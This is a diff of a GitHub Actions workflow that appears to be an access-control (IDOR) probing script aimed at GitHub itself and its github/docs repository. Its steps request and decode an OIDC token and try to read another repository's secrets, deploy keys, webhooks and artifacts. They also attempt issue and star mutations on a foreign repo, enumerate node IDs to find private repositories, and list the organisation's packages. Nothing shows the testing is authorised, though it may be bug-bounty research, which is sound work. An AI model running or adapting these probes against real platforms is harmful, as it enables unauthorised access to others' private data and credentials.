@@ -1,4 +1,4 @@
-name: IDOR Audit
+name: Deep IDOR Audit v2
 on:
   workflow_dispatch:
 jobs:
@@ -6,38 +6,67 @@ jobs:
     runs-on: ubuntu-latest
     permissions:
       contents: read
+      id-token: write
+      actions: read
     env:
       GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
     steps:
-      - name: GraphQL IDOR tests
+      - name: OIDC Token Test
         run: |
-          echo '=== GraphQL node lookup user 1 ==='
-          gh api graphql -f query='{node(id:"MDQ6VXNlcjE="){__typename ...on User{login}}}' 2>&1 || true
-          echo '=== GraphQL node lookup our repo ==='
-          gh api graphql -f query='{node(id:"R_kgDOQuNQjQ=="){__typename ...on Repository{name owner{login} isPrivate}}}' 2>&1 || true
-          echo '=== GraphQL search private repos ==='
-          gh api graphql -f query='{search(query:"org:github is:private",type:REPOSITORY,first:3){repositoryCount nodes{...on Repository{name isPrivate}}}}' 2>&1 || true
-          echo '=== GraphQL org members ==='
-          gh api graphql -f query='{organization(login:"github"){membersWithRole(first:3){totalCount nodes{login}}}}' 2>&1 || true
-      - name: REST API IDOR tests
+          echo "=== OIDC Token Request ==="
+          echo "Token URL: ${ACTIONS_ID_TOKEN_REQUEST_URL:-(not set)}"
+          if [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL}" ]; then
+            OIDC=$(curl -s -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=api://AzureADTokenExchange" 2>&1)
+            echo "OIDC response length: $(echo "$OIDC" | wc -c)"
+            echo "OIDC keys: $(echo "$OIDC" | jq -r 'keys[]' 2>/dev/null || echo 'not json')"
+            TOKEN_VAL=$(echo "$OIDC" | jq -r '.value // empty' 2>/dev/null)
+            if [ -n "$TOKEN_VAL" ]; then
+              HEADER=$(echo "$TOKEN_VAL" | cut -d. -f1 | base64 -d 2>/dev/null)
+              PAYLOAD=$(echo "$TOKEN_VAL" | cut -d. -f2 | base64 -d 2>/dev/null)
+              echo "JWT header: $HEADER"
+              echo "JWT payload keys: $(echo "$PAYLOAD" | jq -r 'keys[]' 2>/dev/null)"
+              echo "JWT iss: $(echo "$PAYLOAD" | jq -r '.iss' 2>/dev/null)"
+              echo "JWT aud: $(echo "$PAYLOAD" | jq -r '.aud' 2>/dev/null)"
+              echo "JWT sub: $(echo "$PAYLOAD" | jq -r '.sub' 2>/dev/null)"
+              echo "JWT repo: $(echo "$PAYLOAD" | jq -r '.repository' 2>/dev/null)"
+            fi
+          else
+            echo "OIDC not available"
+          fi
+      - name: Cross-repo artifact access
         run: |
-          echo '=== Actions caches cross-repo ==='
-          gh api repos/github/docs/actions/caches 2>&1 | head -5 || true
-          echo '=== Secret scanning alerts ==='
-          gh api repos/github/docs/secret-scanning/alerts 2>&1 | head -3 || true
-          echo '=== Dependabot alerts ==='
-          gh api repos/github/docs/dependabot/alerts 2>&1 | head -3 || true
-          echo '=== Code scanning ==='
-          gh api repos/github/docs/code-scanning/alerts 2>&1 | head -3 || true
-          echo '=== Deploy keys ==='
-          gh api repos/github/docs/keys 2>&1 | head -3 || true
-          echo '=== Environments ==='
-          gh api repos/github/docs/environments 2>&1 | head -3 || true
-          echo '=== Webhooks ==='
-          gh api repos/github/docs/hooks 2>&1 | head -3 || true
-          echo '=== Draft releases ==='
-          gh api repos/github/docs/releases 2>&1 | head -5 || true
-          echo '=== Actions secrets ==='
-          gh api repos/github/docs/actions/secrets 2>&1 | head -3 || true
-          echo '=== Actions variables ==='
-          gh api repos/github/docs/actions/variables 2>&1 | head -3 || true
+          echo "=== Artifacts from github/docs ==="
+          gh api repos/github/docs/actions/artifacts --jq '.total_count' 2>&1 || true
+          echo "=== First 3 artifact names ==="
+          gh api repos/github/docs/actions/artifacts --jq '.artifacts[:3]|.[]|"\(.name) id=\(.id) size=\(.size_in_bytes)"' 2>&1 || true
+          echo "=== Try download first artifact ==="
+          FIRST_ID=$(gh api repos/github/docs/actions/artifacts --jq '.artifacts[0].id' 2>/dev/null)
+          if [ -n "$FIRST_ID" ]; then
+            echo "Attempting download of artifact $FIRST_ID..."
+            RESP=$(curl -s -o /dev/null -w "%{http_code}" -L -H "Authorization: token $GH_TOKEN" "https://api.github.com/repos/github/docs/actions/artifacts/$FIRST_ID/zip")
+            echo "Download response code: $RESP"
+          fi
+      - name: GraphQL mutation tests
+        run: |
+          echo "=== Try addStar mutation ==="
+          gh api graphql -f query='mutation{addStar(input:{starrableId:"R_kgDOC01lZw"}){starrable{stargazerCount}}}' 2>&1 || true
+          echo "=== Try createIssue on other repo ==="
+          gh api graphql -f query='mutation{createIssue(input:{repositoryId:"R_kgDOC01lZw",title:"test"}){issue{number}}}' 2>&1 || true
+          echo "=== Try addComment ==="
+          gh api graphql -f query='{repository(owner:"github",name:"docs"){issues(first:1){nodes{id}}}}' 2>&1 || true
+      - name: Private repo node lookup
+        run: |
+          echo "=== Enumerate repo node IDs ==="
+          for i in 1 2 3 100 1000 10000 100000 500000 1000000; do
+            NODE_ID=$(printf "R_kgDO%s" $(printf "%08x" $i | xxd -r -p | base64 | tr -d '\n'))
+            RESULT=$(gh api graphql -f query="{node(id:\"$NODE_ID\"){__typename ...on Repository{name owner{login} isPrivate visibility}}}" --jq '.data.node // .errors[0].message' 2>/dev/null)
+            echo "DB_ID=$i node=$NODE_ID => $RESULT"
+          done
+      - name: Package registry access
+        run: |
+          echo "=== GitHub npm packages ==="
+          gh api orgs/github/packages?package_type=npm --jq '.[0:3]|.[]|"\(.name) vis=\(.visibility)"' 2>&1 || true
+          echo "=== Container packages ==="
+          gh api orgs/github/packages?package_type=container --jq '.[0:3]|.[]|"\(.name) vis=\(.visibility)"' 2>&1 || true
+          echo "=== User packages ==="
+          gh api users/github-actions/packages?package_type=npm 2>&1 | head -3 || true
